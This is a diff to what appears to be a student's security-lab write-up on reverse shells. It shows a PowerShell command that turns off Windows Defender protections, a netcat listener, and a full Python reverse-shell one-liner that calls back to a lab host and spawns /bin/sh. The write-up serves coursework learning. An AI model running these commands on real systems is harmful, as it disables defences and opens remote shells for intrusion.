@@ -72,3 +72,36 @@ To bypass virus protection (we are getting a bit devious and silly):
 ```
 Set-MpPreference -DisableIntrusionPreventionSystem $true -DisableIOAVProtection $true -DisableRealtimeMonitoring $true -DisableScriptScanning $true -EnableControlledFolderAccess Disabled -EnableNetworkProtection AuditMode -Force -MAPSReporting Disabled -SubmitSamplesConsent NeverSend
 ```
+* Go back to windows CMD and rerun the last command
+* In Kali, rerun the nc command
+```
+nc -nlvp 4449
+whoami
+hostname
+```
+
+### Deliverable 3. Access your windows system on SEC335-WAN via remmina (so that you can copy paste). Provide a screenshot similar to the one below that shows the unsuccessful execution of powershell via cmd.exe followed by the successful reverse shell after you figure out how to turn off Windows Defender.
+![image](https://user-images.githubusercontent.com/90120192/200475110-0019cb28-d872-47f2-9931-02e31fba6843.png)
+
+### Deliverable 4. Hit the internet, see if you can create a python2,3 or php reverse shell on any of the linux targets. Provide a screenshot similar to the one below as well as the full text of the command used and the results of the id command invoked on the rocky through the reverse shell.
+* Source: https://highon.coffee/blog/reverse-shell-cheat-sheet/
+* dual kali terminals:
+
+T1:
+```
+ssh benjamin.gifford@cyber@10.0.17.200
+(exucute t2 cmd)
+python3 -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("10.0.17.114",4449));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1); os.dup2(s.fileno(),2);p=subprocess.call(["/bin/sh","-i"]);'
+```
+
+T2:
+```
+nc -nlvp 4449
+```
+![image](https://user-images.githubusercontent.com/90120192/200476534-d8da79a8-e021-4f0f-92a7-880bea505e52.png)
+
+![image](https://user-images.githubusercontent.com/90120192/200476573-c1488b74-262c-4604-80e5-ae7fac872ef7.png)
+
+***
+# Reflection
+Easy enough lab, except for that Deliverable 3 was a bit tricky.
